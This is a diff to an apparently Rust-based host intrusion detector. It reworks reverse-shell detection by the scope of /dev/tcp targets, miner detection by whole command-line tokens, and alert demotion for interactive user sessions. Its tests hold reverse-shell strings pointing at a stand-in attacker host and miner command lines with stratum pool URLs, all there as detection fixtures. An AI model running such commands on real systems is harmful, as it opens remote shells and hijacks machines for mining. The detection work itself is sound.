@@ -3,7 +3,7 @@ use std::sync::OnceLock;
 use anyhow::Result;
 use async_trait::async_trait;
 use regex::Regex;
-use tracing::{debug, info};
+use tracing::{debug, info, warn};
 
 use crate::config::schema::ProcessConfig;
 use crate::core::threat::{ThreatEvent, ThreatSeverity, ThreatType};
@@ -218,38 +218,93 @@ fn build_reverse_shell_sigs() -> Vec<ReverseShellSig> {
     ]
 }
 
+/// Where a bash `/dev/tcp/<host>/<port>` signature points.
+#[derive(Debug, Clone, Copy, PartialEq, Eq, PartialOrd, Ord)]
+enum DevTcpScope {
+    /// localhost / 127.0.0.0/8 / ::1 / 0.0.0.0: a local health check.
+    Loopback,
+    /// RFC 1918, link-local, ULA: LAN or Docker bridge targets.
+    Private,
+    /// A public IP or any hostname we cannot prove is local.
+    Public,
+}
+
+/// Classify one `/dev/tcp/` host. Unknown hostnames are treated as public:
+/// an attacker's listener is an IP literal or an FQDN, never `localhost`.
+fn classify_devtcp_host(host: &str) -> DevTcpScope {
+    let h = host.trim_matches(|c| c == '[' || c == ']');
+    if h == "localhost" || h.ends_with(".localhost") {
+        return DevTcpScope::Loopback;
+    }
+    match h.parse::<std::net::IpAddr>() {
+        Ok(ip) => {
+            let ip = crate::util::ip::canonicalize(ip);
+            if ip.is_loopback() || ip.is_unspecified() {
+                DevTcpScope::Loopback
+            } else if crate::util::ip::is_private(&ip) {
+                DevTcpScope::Private
+            } else {
+                DevTcpScope::Public
+            }
+        }
+        Err(_) => DevTcpScope::Public,
+    }
+}
+
+static DEVTCP_TARGET_RE: OnceLock<Regex> = OnceLock::new();
+
+/// Widest scope among every `/dev/tcp/<host>/` target in the cmdline, or
+/// `None` if there is no target. Using the widest scope means a payload that
+/// mentions a loopback target as a decoy (`... /dev/tcp/127.0.0.1/1`) next
+/// to a public one is still classified Public.
+fn devtcp_scope(cmdline_lower: &str) -> Option<DevTcpScope> {
+    let re = DEVTCP_TARGET_RE.get_or_init(|| {
+        Regex::new(&format!(r#"{}([^/\s'"]+)/"#, DEVTCP_PREFIX_RE))
+            .expect("static devtcp target regex must compile")
+    });
+    re.captures_iter(cmdline_lower)
+        .filter_map(|c| c.get(1))
+        .map(|m| classify_devtcp_host(m.as_str()))
+        .max()
+}
+
+/// A reverse-shell signature hit.
+#[derive(Debug)]
+struct ReverseShellMatch {
+    name: &'static str,
+    snippet: String,
+    /// For bash `/dev/tcp/` signatures: where the socket points.
+    devtcp_scope: Option<DevTcpScope>,
+}
+
 /// Try to match any reverse-shell signature against `cmdline_lower`.
-/// Returns the signature name and the matched substring if any.
-fn match_reverse_shell(cmdline_lower: &str) -> Option<(&'static str, String)> {
+///
+/// Bash `/dev/tcp/` signatures whose targets are all loopback are skipped
+/// (health checks). Private-only targets still match but carry
+/// `DevTcpScope::Private`, which the caller demotes to an alert.
+fn match_reverse_shell(cmdline_lower: &str) -> Option<ReverseShellMatch> {
     for sig in reverse_shell_sigs().iter() {
         if let Some(snippet) = sig.match_cmdline(cmdline_lower) {
-            // Localhost /dev/tcp/ targets are health-checks, not reverse shells.
-            // Apply the v2.6.1 carve-out to bash signatures.
+            let mut scope = None;
             if sig.language == "bash" {
-                let is_localhost = DEVTCP_LOCALHOST_TARGETS
-                    .iter()
-                    .any(|t| cmdline_lower.contains(&t.to_lowercase()));
-                if is_localhost {
+                scope = devtcp_scope(cmdline_lower);
+                if scope == Some(DevTcpScope::Loopback) {
                     debug!(
                         signature = sig.name,
-                        "Skipping bash /dev/tcp/ match: localhost health-check"
+                        "Skipping bash /dev/tcp/ match: loopback health-check"
                     );
                     continue;
                 }
             }
-            return Some((sig.name, snippet));
+            return Some(ReverseShellMatch {
+                name: sig.name,
+                snippet,
+                devtcp_scope: scope,
+            });
         }
     }
     None
 }
-
-/// Localhost targets in /dev/tcp/ that are health-checks, not reverse shells.
-const DEVTCP_LOCALHOST_TARGETS: &[&str] = &[
-    "/dev/tcp/localhost/",
-    "/dev/tcp/127.0.0.1/",
-    "/dev/tcp/::1/",
-    "/dev/tcp/0.0.0.0/",
-];
 
 /// Known legitimate tools that use python/shell with network sockets.
 /// Whitelisted from the socket-FD reverse shell heuristic.
@@ -293,24 +348,252 @@ const KNOWN_LEGITIMATE_TOOLS: &[&str] = &[
     "jupyter",
 ];
 
-/// Suspicious cmdline flags/patterns that indicate crypto mining.
-const MINER_CMDLINE_PATTERNS: &[&str] = &[
-    "--algo",
-    "--pool",
-    "stratum+tcp://",
-    "stratum+ssl://",
-    "-o pool.",
-    "--donate-level",
-    "--coin",
-    "--randomx",
-    "-o stratum",
-    "--threads",
-    "--cpu-priority",
-    "cryptonight",
-    "randomx",
-    "kawpow",
-    "ethash",
+// ---------------------------------------------------------------------------
+// v4 WP-D miner cmdline evidence
+// ---------------------------------------------------------------------------
+//
+// Pre-v4 the detector substring-matched flags like `--pool` and `--threads`
+// on the space-joined cmdline, so `vllm serve ... --runner pooling
+// --pooler-config {...}` and a Claude Code shell snapshot were flagged as
+// miners. v4 requires real mining evidence and compares flags as whole
+// tokens.
+
+/// Ports used almost exclusively by mining pools.
+const MINER_POOL_PORT_RE: &str = r":(?:3333|4444|5555|7777|14444)\b";
+
+static STRATUM_RE: OnceLock<Regex> = OnceLock::new();
+static POOL_URL_RE: OnceLock<Regex> = OnceLock::new();
+
+/// Split argv into whole tokens. argv is already NUL-split; each element is
+/// additionally split on whitespace so `sh -c "./xmrig -o ..."` is seen too.
+/// Surrounding quotes and shell punctuation are trimmed and tokens are
+/// lowercased.
+fn argv_tokens(argv: &[String]) -> Vec<String> {
+    argv.iter()
+        .flat_map(|a| a.split_whitespace())
+        .map(|t| {
+            t.trim_matches(|c| matches!(c, '"' | '\'' | '`' | ';' | '(' | ')'))
+                .to_lowercase()
+        })
+        .filter(|t| !t.is_empty())
+        .collect()
+}
+
+fn is_algo_flag(tok: &str) -> bool {
+    matches!(tok, "-a" | "--algo" | "--algorithm" | "--coin")
+        || ["-a=", "--algo=", "--algorithm=", "--coin="]
+            .iter()
+            .any(|p| tok.starts_with(p))
+}
+
+/// Return a human-readable reason if `argv` carries real crypto-miner
+/// evidence:
+/// - a `stratum+tcp|ssl|tls://` URL,
+/// - a `--donate-level` flag (XMRig family), or
+/// - `-o`/`--url` pointing at a pool-like host (`pool.` or a typical pool
+///   port) together with an algorithm flag (`-a`, `--algo`, `--coin`).
+///
+/// A bare `--pool`, `--threads`, `randomx`, etc. is NOT evidence.
+fn match_miner_cmdline(argv: &[String]) -> Option<String> {
+    let stratum = STRATUM_RE.get_or_init(|| {
+        Regex::new(r"stratum2?\+(?:tcp|ssl|tls)://").expect("static stratum regex")
+    });
+    let pool_url = POOL_URL_RE.get_or_init(|| {
+        Regex::new(&format!(r"{}|pool\.", MINER_POOL_PORT_RE)).expect("static pool url regex")
+    });
+
+    let tokens = argv_tokens(argv);
+
+    if let Some(t) = tokens.iter().find(|t| stratum.is_match(t)) {
+        return Some(format!("stratum pool URL '{}'", truncate_string(t, 120)));
+    }
+    if tokens
+        .iter()
+        .any(|t| t == "--donate-level" || t.starts_with("--donate-level="))
+    {
+        return Some("miner flag '--donate-level'".to_string());
+    }
+
+    let has_algo = tokens.iter().any(|t| is_algo_flag(t));
+    if has_algo {
+        for (i, t) in tokens.iter().enumerate() {
+            let value = if t == "-o" || t == "--url" {
+                tokens.get(i + 1).map(String::as_str)
+            } else {
+                t.strip_prefix("--url=")
+            };
+            if let Some(v) = value {
+                if pool_url.is_match(v) {
+                    return Some(format!(
+                        "pool URL '{}' with an algorithm flag",
+                        truncate_string(v, 120)
+                    ));
+                }
+            }
+        }
+    }
+    None
+}
+
+// ---------------------------------------------------------------------------
+// v4 WP-D user-session protection
+// ---------------------------------------------------------------------------
+
+/// Maximum number of parent hops when looking for an interactive session.
+const MAX_SESSION_HOPS: usize = 64;
+
+/// The bits of a process-table entry the session walk needs.
+#[derive(Debug, Clone)]
+struct ProcNode {
+    ppid: u32,
+    comm: String,
+    /// Only populated when it matters (comm == "systemd").
+    cmdline: Vec<String>,
+}
+
+/// Exact `comm` names (lowercase) of interactive-session processes.
+const SESSION_COMMS: &[&str] = &[
+    "gnome-shell",
+    "plasmashell",
+    "sshd",
+    "sshd-session",
+    "login",
+    "screen",
+    "code",
+    "claude",
+    "cursor",
+    // Terminal emulators whose comm lacks "term".
+    "konsole",
+    "kitty",
+    "alacritty",
+    "foot",
+    "tilix",
+    "guake",
+    "yakuake",
+    "ghostty",
+    "urxvt",
+    "rxvt",
 ];
+
+/// Is this process the root of an interactive user session?
+fn is_interactive_session(comm: &str, cmdline: &[String]) -> bool {
+    let c = comm.to_lowercase();
+    if SESSION_COMMS.contains(&c.as_str())
+        || c.starts_with("gnome-session")
+        || c.starts_with("tmux")
+        || c.contains("term")
+    {
+        return true;
+    }
+    c == "systemd" && cmdline.iter().any(|a| a == "--user")
+}
+
+/// Walk up from `pid` (excluding `pid` itself) through `lookup` and return
+/// the comm of the first interactive-session ancestor, if any. Stops after
+/// `MAX_SESSION_HOPS`, at pid 0/1, or on a self-referencing entry.
+fn find_session_ancestor<F>(pid: u32, lookup: F) -> Option<String>
+where
+    F: Fn(u32) -> Option<ProcNode>,
+{
+    let mut current = lookup(pid)?.ppid;
+    for _ in 0..MAX_SESSION_HOPS {
+        if current <= 1 {
+            return None;
+        }
+        let node = lookup(current)?;
+        if is_interactive_session(&node.comm, &node.cmdline) {
+            return Some(node.comm);
+        }
+        if node.ppid == current {
+            return None;
+        }
+        current = node.ppid;
+    }
+    None
+}
+
+/// Real process-table lookup for `find_session_ancestor`, from
+/// `/proc/<pid>/stat` (ppid, comm) and, for systemd only, `/proc/<pid>/cmdline`.
+fn read_proc_node(pid: u32) -> Option<ProcNode> {
+    let stat = std::fs::read_to_string(format!("/proc/{}/stat", pid)).ok()?;
+    let open = stat.find('(')?;
+    let close = stat.rfind(')')?;
+    let comm = stat.get(open + 1..close)?.to_string();
+    let ppid = stat
+        .get(close + 2..)?
+        .split_whitespace()
+        .nth(1)?
+        .parse()
+        .ok()?;
+    let cmdline = if comm == "systemd" {
+        std::fs::read_to_string(format!("/proc/{}/cmdline", pid))
+            .unwrap_or_default()
+            .split('\0')
+            .filter(|s| !s.is_empty())
+            .map(str::to_string)
+            .collect()
+    } else {
+        Vec::new()
+    };
+    Some(ProcNode {
+        ppid,
+        comm,
+        cmdline,
+    })
+}
+
+/// Login-user uid range `(UID_MIN, UID_MAX)` from `/etc/login.defs` content,
+/// defaulting to (1000, 60000). UID_MAX keeps `nobody` (65534) out.
+fn parse_login_defs_uid_range(content: &str) -> (u32, u32) {
+    let mut min = 1000;
+    let mut max = 60000;
+    for line in content.lines() {
+        let mut parts = line.split_whitespace();
+        match (
+            parts.next(),
+            parts.next().and_then(|v| v.parse::<u32>().ok()),
+        ) {
+            (Some("UID_MIN"), Some(v)) => min = v,
+            (Some("UID_MAX"), Some(v)) => max = v,
+            _ => {}
+        }
+    }
+    if max < min {
+        max = u32::MAX;
+    }
+    (min, max)
+}
+
+fn login_uid_range() -> (u32, u32) {
+    static RANGE: OnceLock<(u32, u32)> = OnceLock::new();
+    *RANGE.get_or_init(|| {
+        parse_login_defs_uid_range(&std::fs::read_to_string("/etc/login.defs").unwrap_or_default())
+    })
+}
+
+/// Demote a kill-bound event to Medium/alert.
+///
+/// The response engine routes any event tagged `degraded_by_dev_parent: true`
+/// through severity defaults (Medium -> Alert) instead of the per-type
+/// `kill` override, so every demotion sets that tag; `demotion_reason` says
+/// which safety pin fired.
+fn demote_to_alert(mut event: ThreatEvent, reason: &str) -> ThreatEvent {
+    if event.severity > ThreatSeverity::Medium {
+        event
+            .details
+            .insert("severity_pre_demotion".into(), event.severity.to_string());
+        event.severity = ThreatSeverity::Medium;
+    }
+    event
+        .details
+        .insert("degraded_by_dev_parent".into(), "true".into());
+    event.details.insert("response_hint".into(), "alert".into());
+    event
+        .details
+        .entry("demotion_reason".into())
+        .or_insert_with(|| reason.to_string());
+    event
+}
 
 /// Get the parent PID from /proc/[pid]/stat.
 fn get_parent_pid(pid: u32) -> Option<u32> {
@@ -375,11 +658,79 @@ fn enrich_with_parent(mut event: ThreatEvent, pid: u32) -> ThreatEvent {
 /// suspicious binaries running from temp directories.
 pub struct ProcessModule {
     config: ProcessConfig,
+    /// Compiled `benign_exec_patterns` (invalid entries skipped).
+    benign_exec: Vec<Regex>,
+    /// Login-user uid range `(UID_MIN, UID_MAX)`.
+    login_uids: (u32, u32),
 }
 
 impl ProcessModule {
     pub fn new(config: ProcessConfig) -> Self {
-        Self { config }
+        Self::with_uid_range(config, login_uid_range())
+    }
+
+    /// Construct with an explicit login-user uid range (tests).
+    fn with_uid_range(config: ProcessConfig, login_uids: (u32, u32)) -> Self {
+        let benign_exec = config
+            .benign_exec_patterns
+            .iter()
+            .filter_map(|p| match Regex::new(p) {
+                Ok(re) => Some(re),
+                Err(e) => {
+                    warn!(pattern = %p, error = %e, "Ignoring invalid process.benign_exec_patterns entry");
+                    None
+                }
+            })
+            .collect();
+        Self {
+            config,
+            benign_exec,
+            login_uids,
+        }
+    }
+
+    fn is_login_uid(&self, uid: u32) -> bool {
+        uid >= self.login_uids.0 && uid <= self.login_uids.1
+    }
+
+    /// True if `exe_path` matches a benign build/test artefact pattern and
+    /// the process belongs to root or a login user. Service accounts never
+    /// get the exemption (a compromised daemon could otherwise drop its
+    /// payload under `/tmp/go-build1/`).
+    fn is_benign_exec(&self, exe_path: &str, uid: u32) -> bool {
+        if uid != 0 && !self.is_login_uid(uid) {
+            return false;
+        }
+        let clean = exe_path.strip_suffix(" (deleted)").unwrap_or(exe_path);
+        self.benign_exec.iter().any(|re| re.is_match(clean))
+    }
+
+    /// v4 WP-D: demote a kill-bound event when its process belongs to a
+    /// login user and descends from an interactive session. `session` is the
+    /// result of `find_session_ancestor` for the event's pid.
+    fn maybe_protect_user_session(
+        &self,
+        event: ThreatEvent,
+        uid: u32,
+        session: Option<String>,
+    ) -> ThreatEvent {
+        if !self.config.protect_user_sessions
+            || event.severity <= ThreatSeverity::Medium
+            || !self.is_login_uid(uid)
+        {
+            return event;
+        }
+        let Some(ancestor) = session else {
+            return event;
+        };
+        debug!(
+            session_ancestor = %ancestor,
+            uid,
+            "Process event demoted to medium/alert (protected user session)"
+        );
+        demote_to_alert(event, "protected_user_session")
+            .with_detail("protected_user_session", "true")
+            .with_detail("session_ancestor", ancestor)
     }
 
     /// Enumerate all processes and return their ProcInfo, skipping any that
@@ -452,7 +803,6 @@ impl ProcessModule {
         for proc in processes {
             let name_lower = proc.name.to_lowercase();
             let cmdline_joined = proc.cmdline.join(" ");
-            let cmdline_lower = cmdline_joined.to_lowercase();
 
             let mut is_miner = false;
             let mut reason = String::new();
@@ -470,18 +820,15 @@ impl ProcessModule {
                 }
             }
 
-            // Check cmdline for miner-related flags
+            // Check argv for real mining evidence (whole-token match).
             if !is_miner {
-                for pattern in MINER_CMDLINE_PATTERNS {
-                    if cmdline_lower.contains(&pattern.to_lowercase()) {
-                        is_miner = true;
-                        reason = format!(
-                            "Command line contains miner pattern '{}': {}",
-                            pattern,
-                            truncate_string(&cmdline_joined, 200)
-                        );
-                        break;
-                    }
+                if let Some(why) = match_miner_cmdline(&proc.cmdline) {
+                    is_miner = true;
+                    reason = format!(
+                        "Command line has {}: {}",
+                        why,
+                        truncate_string(&cmdline_joined, 200)
+                    );
                 }
             }
 
@@ -657,18 +1004,10 @@ impl ProcessModule {
             Some(n) => n.clone(),
             None => return event,
         };
-        let prior = event.severity;
-        event.severity = ThreatSeverity::Medium;
-        event
-            .details
-            .insert("degraded_by_dev_parent".into(), "true".into());
         event
             .details
             .insert("dev_parent_ancestor".into(), matched.clone());
-        event
-            .details
-            .insert("severity_pre_demotion".into(), prior.to_string());
-        event.details.insert("response_hint".into(), "alert".into());
+        let event = demote_to_alert(event, "dev_parent");
         debug!(
             dev_parent_ancestor = %matched,
             "Reverse-shell match demoted to medium/alert (dev parent in ancestry)"
@@ -712,20 +1051,29 @@ impl ProcessModule {
             // `import socket` Python scripts — incident 20260509004453373-1434).
             let sig_match = match_reverse_shell(&cmdline_lower);
 
-            if let Some((sig_name, snippet)) = sig_match {
+            if let Some(m) = sig_match {
+                let sig_name = m.name;
                 let description = format!(
                     "Reverse shell pattern in cmdline: PID {} ({}) matched signature '{}'",
                     proc.pid, proc.name, sig_name
                 );
 
-                let event = ThreatEvent::new(ThreatType::ReverseShell, "process", &description)
+                let mut event = ThreatEvent::new(ThreatType::ReverseShell, "process", &description)
                     .with_severity(ThreatSeverity::Critical)
                     .with_detail("pid", proc.pid.to_string())
                     .with_detail("name", &proc.name)
+                    .with_detail("uid", proc.uid.to_string())
                     .with_detail("matched_pattern", sig_name)
-                    .with_detail("matched_snippet", truncate_string(&snippet, 200))
+                    .with_detail("matched_snippet", truncate_string(&m.snippet, 200))
                     .with_detail("cmdline", truncate_string(&cmdline_joined, 500))
                     .with_detail("detection_method", "cmdline_pattern");
+                // v4 WP-D: a /dev/tcp socket to a LAN/Docker address is a
+                // port probe far more often than a shell; record it, never
+                // kill for it. Public targets stay critical.
+                if m.devtcp_scope == Some(DevTcpScope::Private) {
+                    event = demote_to_alert(event, "devtcp_private_target")
+                        .with_detail("devtcp_target_scope", "private");
+                }
                 let event = enrich_with_parent(event, proc.pid);
                 let ancestry = process_ancestry_names(proc.pid, 16);
                 let event = self.maybe_demote_for_dev_parent(event, &dev_parent_set, &ancestry);
@@ -857,6 +1205,18 @@ impl ProcessModule {
                 Some(e) => e,
                 None => continue,
             };
+
+            // v4 WP-D: known build/test artefacts (go test binaries, cargo
+            // installs, pytest temp dirs, ...) are not suspicious at all.
+            if self.is_benign_exec(exe_path, proc.uid) {
+                debug!(
+                    pid = proc.pid,
+                    name = %proc.name,
+                    exe = %exe_path,
+                    "Skipping binary matching benign_exec_patterns"
+                );
+                continue;
+            }
 
             let mut suspicious = false;
             let mut reason = String::new();
@@ -1001,6 +1361,27 @@ impl ScanModule for ProcessModule {
         threats.extend(self.detect_reverse_shells(&processes));
         threats.extend(self.detect_suspicious_binaries(&processes));
 
+        // v4 WP-D: never kill a login user's interactive-session work.
+        if self.config.protect_user_sessions {
+            let uids: std::collections::HashMap<u32, u32> =
+                processes.iter().map(|p| (p.pid, p.uid)).collect();
+            threats = threats
+                .into_iter()
+                .map(|t| {
+                    let pid = t.details.get("pid").and_then(|p| p.parse::<u32>().ok());
+                    match pid.and_then(|pid| uids.get(&pid).map(|uid| (pid, *uid))) {
+                        Some((pid, uid))
+                            if t.severity > ThreatSeverity::Medium && self.is_login_uid(uid) =>
+                        {
+                            let session = find_session_ancestor(pid, read_proc_node);
+                            self.maybe_protect_user_session(t, uid, session)
+                        }
+                        _ => t,
+                    }
+                })
+                .collect();
+        }
+
         // Enrich threats with container info if applicable
         for threat in &mut threats {
             if let Some(pid_str) = threat.details.get("pid") {
@@ -1061,12 +1442,457 @@ mod tests {
     #[test]
     fn test_devtcp_remote_is_reverse_shell() {
         // Actual remote reverse shell — assembled from fragments.
-        let cmd = join(&["bash ", "-i ", ">& ", "/dev/tcp/", "10.0.0.1/4444 0>&1"]);
+        let cmd = join(&["bash ", "-i ", ">& ", "/dev/tcp/", "203.0.113.9/4444 0>&1"]);
+        let m = match_reverse_shell(&cmd.to_lowercase());
         assert!(
-            match_reverse_shell(&cmd.to_lowercase()).is_some(),
+            m.is_some(),
             "Remote TCP-pseudo-device payload should match: {}",
             cmd
         );
+        assert_eq!(m.unwrap().devtcp_scope, Some(DevTcpScope::Public));
+
+        // Hostname targets are treated as public.
+        let cmd = join(&[
+            "bash ",
+            "-i ",
+            ">& ",
+            "/dev/tcp/",
+            "evil.example.com/443 0>&1",
+        ]);
+        assert_eq!(
+            match_reverse_shell(&cmd.to_lowercase())
+                .unwrap()
+                .devtcp_scope,
+            Some(DevTcpScope::Public)
+        );
+    }
+
+    #[test]
+    fn test_devtcp_private_target_matches_with_private_scope() {
+        // LAN / Docker-bridge port probe: still a match (recorded) but
+        // scoped Private so the detector demotes it to an alert.
+        let cmd = join(&["bash ", "-i ", ">& ", "/dev/tcp/", "10.0.0.1/4444 0>&1"]);
+        let m = match_reverse_shell(&cmd.to_lowercase()).expect("private target still matches");
+        assert_eq!(m.devtcp_scope, Some(DevTcpScope::Private));
+
+        // The `timeout` port-probe shape from production, to a LAN host.
+        let probe = join(&[
+            "timeout 1 bash -c exec 3<>",
+            "/dev/tcp/",
+            "192.168.1.20/5432 && echo open >&3",
+        ]);
+        let m = match_reverse_shell(&probe.to_lowercase()).expect("bash_devtcp_exec");
+        assert_eq!(m.name, "bash_devtcp_exec");
+        assert_eq!(m.devtcp_scope, Some(DevTcpScope::Private));
+
+        // Loopback probe under timeout: no match at all.
+        let local = join(&["timeout 1 bash -c exec 3<>", "/dev/tcp/", "127.0.0.1/8080"]);
+        assert!(match_reverse_shell(&local.to_lowercase()).is_none());
+    }
+
+    #[test]
+    fn test_devtcp_loopback_decoy_does_not_hide_public_target() {
+        // Pre-v4, any loopback target anywhere in the cmdline skipped the
+        // match. A decoy loopback reference must not hide a public target.
+        let cmd = join(&[
+            "bash -i >& ",
+            "/dev/tcp/",
+            "203.0.113.9/4444 0>&1 # ",
+            "/dev/tcp/",
+            "127.0.0.1/1",
+        ]);
+        let m = match_reverse_shell(&cmd.to_lowercase()).expect("must still match");
+        assert_eq!(m.devtcp_scope, Some(DevTcpScope::Public));
+    }
+
+    #[test]
+    fn test_classify_devtcp_host() {
+        assert_eq!(classify_devtcp_host("localhost"), DevTcpScope::Loopback);
+        assert_eq!(classify_devtcp_host("127.0.0.53"), DevTcpScope::Loopback);
+        assert_eq!(classify_devtcp_host("::1"), DevTcpScope::Loopback);
+        assert_eq!(classify_devtcp_host("0.0.0.0"), DevTcpScope::Loopback);
+        assert_eq!(classify_devtcp_host("172.17.0.2"), DevTcpScope::Private);
+        assert_eq!(classify_devtcp_host("169.254.1.1"), DevTcpScope::Private);
+        assert_eq!(classify_devtcp_host("8.8.8.8"), DevTcpScope::Public);
+        assert_eq!(classify_devtcp_host("db"), DevTcpScope::Public);
+    }
+
+    // -- v4 WP-D miner evidence -------------------------------------------
+
+    fn argv(parts: &[&str]) -> Vec<String> {
+        parts.iter().map(|s| s.to_string()).collect()
+    }
+
+    #[test]
+    fn test_vllm_pooler_cmdline_is_not_a_miner() {
+        let vllm = argv(&[
+            "/usr/bin/python3",
+            "/usr/local/bin/vllm",
+            "serve",
+            "/models/Octen/Octen-Embedding-4B",
+            "--served-model-name",
+            "octen-emb-4b-bf16",
+            "--runner",
+            "pooling",
+            "--convert",
+            "embed",
+            "--pooler-config",
+            "{\"pooling_type\": \"LAST\", \"normalize\": true}",
+        ]);
+        assert_eq!(match_miner_cmdline(&vllm), None);
+    }
+
+    #[test]
+    fn test_claude_shell_snapshot_is_not_a_miner() {
+        let claude = argv(&[
+            "/bin/bash",
+            "-c",
+            "source /home/chris/.claude/shell-snapshots/snapshot-bash-1766-abc.sh 2>/dev/null \
+             || true && \\builtin shopt -u extglob 2>/dev/null || true && eval \
+             'grep -rn -- --pool src/ && ./run --pool 4 --threads 8 --algo-docs' \
+             < /dev/null && pwd -P >| /tmp/claude-1a2b-cwd",
+        ]);
+        assert_eq!(match_miner_cmdline(&claude), None);
+    }
+
+    #[test]
+    fn test_bare_pool_flag_is_not_a_miner() {
+        assert_eq!(match_miner_cmdline(&argv(&["worker", "--pool", "8"])), None);
+        assert_eq!(
+            match_miner_cmdline(&argv(&["gunicorn", "--threads", "4", "app:app"])),
+            None
+        );
+        // Pool-like -o without an algorithm flag is not enough on its own.
+        assert_eq!(
+            match_miner_cmdline(&argv(&["curl", "-o", "pool.json", "https://x/pool.json"])),
+            None
+        );
+    }
+
+    #[test]
+    fn test_real_xmrig_cmdline_is_a_miner() {
+        let xmrig = argv(&[
+            "./xmrig",
+            "-o",
+            "pool.supportxmr.com:3333",
+            "-u",
+            "4AdUndXHHZ6cfufTMvppY6JwXNouMBzSkbLYfpAV5Usx",
+            "--donate-level",
+            "1",
+            "-a",
+            "rx/0",
+        ]);
+        assert!(match_miner_cmdline(&xmrig).is_some());
+    }
+
+    #[test]
+    fn test_renamed_miner_with_stratum_is_a_miner() {
+        let renamed = argv(&[
+            "/dev/shm/.x/kworkerd",
+            "-o",
+            "stratum+tcp://203.0.113.50:14444",
+            "-u",
+            "wallet",
+        ]);
+        let why = match_miner_cmdline(&renamed).expect("stratum URL is miner evidence");
+        assert!(why.contains("stratum"));
+
+        // Same payload hidden inside a `sh -c` string.
+        let via_sh = argv(&[
+            "sh",
+            "-c",
+            "cd /tmp && ./systemd-helper --url=stratum+ssl://pool.example:443 -u w",
+        ]);
+        assert!(match_miner_cmdline(&via_sh).is_some());
+    }
+
+    #[test]
+    fn test_pool_url_with_algo_flag_is_a_miner() {
+        let m = argv(&[
+            "./upd",
+            "-o",
+            "xmr.example.net:4444",
+            "--algo=rx/0",
+            "-u",
+            "w",
+        ]);
+        assert!(match_miner_cmdline(&m).is_some());
+        let m = argv(&["./upd", "--url", "pool.hashvault.pro:80", "-a", "rx/0"]);
+        assert!(match_miner_cmdline(&m).is_some());
+    }
+
+    #[test]
+    fn test_detect_crypto_miners_uses_token_matching() {
+        let module = ProcessModule::with_uid_range(ProcessConfig::default(), (1000, 60000));
+        let vllm = ProcInfo {
+            pid: u32::MAX - 1,
+            name: "python3".into(),
+            exe: Some("/usr/bin/python3".into()),
+            cmdline: argv(&[
+                "/usr/bin/python3",
+                "vllm",
+                "serve",
+                "m",
+                "--runner",
+                "pooling",
+            ]),
+            uid: 1000,
+        };
+        let renamed = ProcInfo {
+            pid: u32::MAX - 2,
+            name: "kworkerd".into(),
+            exe: Some("/dev/shm/kworkerd".into()),
+            cmdline: argv(&["/dev/shm/kworkerd", "-o", "stratum+tcp://203.0.113.50:3333"]),
+            uid: 33,
+        };
+        let threats = module.detect_crypto_miners(&[vllm, renamed]);
+        assert_eq!(threats.len(), 1);
+        assert_eq!(threats[0].details.get("name").unwrap(), "kworkerd");
+    }
+
+    // -- v4 WP-D user-session protection -----------------------------------
+
+    fn fake_table(entries: &[(u32, u32, &str, &[&str])]) -> impl Fn(u32) -> Option<ProcNode> {
+        let map: std::collections::HashMap<u32, ProcNode> = entries
+            .iter()
+            .map(|(pid, ppid, comm, cmd)| {
+                (
+                    *pid,
+                    ProcNode {
+                        ppid: *ppid,
+                        comm: comm.to_string(),
+                        cmdline: cmd.iter().map(|s| s.to_string()).collect(),
+                    },
+                )
+            })
+            .collect();
+        move |pid| map.get(&pid).cloned()
+    }
+
+    #[test]
+    fn test_session_ancestor_found_through_terminal() {
+        // systemd(1) -> gnome-terminal-(2000) -> bash(2001) -> go(2002) -> sweep.test(2003)
+        let table = fake_table(&[
+            (1, 0, "systemd", &["/sbin/init"]),
+            (2000, 1, "gnome-terminal-", &[]),
+            (2001, 2000, "bash", &[]),
+            (2002, 2001, "go", &[]),
+            (2003, 2002, "sweep.test", &[]),
+        ]);
+        assert_eq!(
+            find_session_ancestor(2003, &table),
+            Some("gnome-terminal-".to_string())
+        );
+    }
+
+    #[test]
+    fn test_session_ancestor_systemd_user_requires_user_flag() {
+        let table = fake_table(&[
+            (1, 0, "systemd", &["/sbin/init", "splash"]),
+            (900, 1, "systemd", &["/usr/lib/systemd/systemd", "--user"]),
+            (901, 900, "pm-bot-single", &[]),
+            (500, 1, "cron", &[]),
+            (501, 500, "sh", &[]),
+        ]);
+        assert_eq!(find_session_ancestor(901, &table), Some("systemd".into()));
+        // A cron job under PID 1 has no session ancestor; pid 1 (system
+        // systemd, no --user) is never a session.
+        assert_eq!(find_session_ancestor(501, &table), None);
+    }
+
+    #[test]
+    fn test_session_ancestor_walk_is_bounded_and_loop_safe() {
+        // A self-referencing entry terminates.
+        let table = fake_table(&[(10, 11, "a", &[]), (11, 11, "b", &[])]);
+        assert_eq!(find_session_ancestor(10, &table), None);
+        // A two-node cycle terminates via the hop limit.
+        let table = fake_table(&[(20, 21, "x", &[]), (21, 20, "y", &[])]);
+        assert_eq!(find_session_ancestor(20, &table), None);
+        // A session root more than 64 hops up is not found.
+        let mut rows: Vec<(u32, u32, String)> = vec![(100, 1, "sshd".into())];
+        for pid in 101..=200u32 {
+            rows.push((pid, pid - 1, "sh".into()));
+        }
+        let map: std::collections::HashMap<u32, ProcNode> = rows
+            .into_iter()
+            .map(|(pid, ppid, comm)| {
+                (
+                    pid,
+                    ProcNode {
+                        ppid,
+                        comm,
+                        cmdline: vec![],
+                    },
+                )
+            })
+            .collect();
+        let lookup = |pid: u32| map.get(&pid).cloned();
+        assert_eq!(find_session_ancestor(200, lookup), None);
+        assert_eq!(find_session_ancestor(150, lookup), Some("sshd".into()));
+    }
+
+    #[test]
+    fn test_is_interactive_session_names() {
+        for c in [
+            "gnome-session-b",
+            "gnome-shell",
+            "plasmashell",
+            "sshd",
+            "sshd-session",
+            "login",
+            "tmux: server",
+            "screen",
+            "SCREEN",
+            "code",
+            "claude",
+            "cursor",
+            "gnome-terminal-",
+            "xfce4-terminal",
+            "konsole",
+            "kitty",
+            "alacritty",
+            "wezterm-gui",
+        ] {
+            assert!(is_interactive_session(c, &[]), "{c} should be a session");
+        }
+        for c in [
+            "systemd",
+            "cron",
+            "dockerd",
+            "containerd-shim",
+            "nginx",
+            "bash",
+        ] {
+            assert!(!is_interactive_session(c, &[]), "{c} is not a session");
+        }
+        assert!(is_interactive_session(
+            "systemd",
+            &["/lib/systemd/systemd".into(), "--user".into()]
+        ));
+    }
+
+    #[test]
+    fn test_parse_login_defs_uid_range() {
+        assert_eq!(parse_login_defs_uid_range(""), (1000, 60000));
+        let defs = "# comment\nUID_MIN\t\t\t  500\nUID_MAX 29999\nSYS_UID_MIN 100\n";
